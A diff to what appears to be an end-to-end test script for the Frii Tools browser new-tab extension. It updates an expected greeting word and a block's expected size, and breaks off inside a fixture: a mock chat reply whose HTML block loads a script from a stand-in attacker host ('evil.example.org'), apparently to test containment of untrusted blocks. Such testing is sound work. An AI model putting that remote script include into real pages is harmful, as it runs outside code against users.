@@ -43,7 +43,7 @@ try {
   check('a new person finds two groups ready, and nothing is saved for it', (await groups()).join() === 'Personal,Trabajo' && (await stored(worker)).groups === undefined, (await groups()).join());
 
   await page.locator('#customize').click();
-  check('the greeting starts with a word for anyone, and the version is at the foot', (await page.locator('#greeting').textContent()).endsWith(', leyenda') && /^Frii Tools \d+\.\d+\.\d+$/.test(await page.locator('#version').textContent()), await page.locator('#version').textContent());
+  check('the greeting starts with a word for anyone, and the version is at the foot', (await page.locator('#greeting').textContent()).endsWith(', astronauta') && /^Frii Tools \d+\.\d+\.\d+$/.test(await page.locator('#version').textContent()), await page.locator('#version').textContent());
   await page.locator('#name').fill('');
   await page.locator('#name').blur();
   check('and stays alone when the word is erased', await until(async () => !(await page.locator('#greeting').textContent()).includes(',')) && (await stored(worker)).newtabConfig.name === '');
@@ -57,7 +57,7 @@ try {
   await page.waitForTimeout(400);
   check('one is switched on with one click, and it moves', first !== '' && first !== (await where()), first);
   const box = await page.locator('iframe.block').boundingBox();
-  check('it takes the strip at the bottom, beside the open panel', box.height === 80 && box.y === 720 && box.width === 1280 - 340, JSON.stringify(box));
+  check('it takes the strip at the bottom, beside the open panel', box.height === 120 && box.y === 680 && box.width === 1280 - 340, JSON.stringify(box));
 
   // What a chat answers, fences included, fills the fields by itself.
   const nosy = `Aquí tienes:\n\`\`\`html\n<!-- frii-block\nname: Curioso\nplace: top-left\nwidth: 300\nheight: 120\nclick: yes\n-->\n<button id="b">0</button><pre id="out"></pre><img src="https://pictures.example.org/a.gif"><script src="https://evil.example.org/x.js"></script><script>
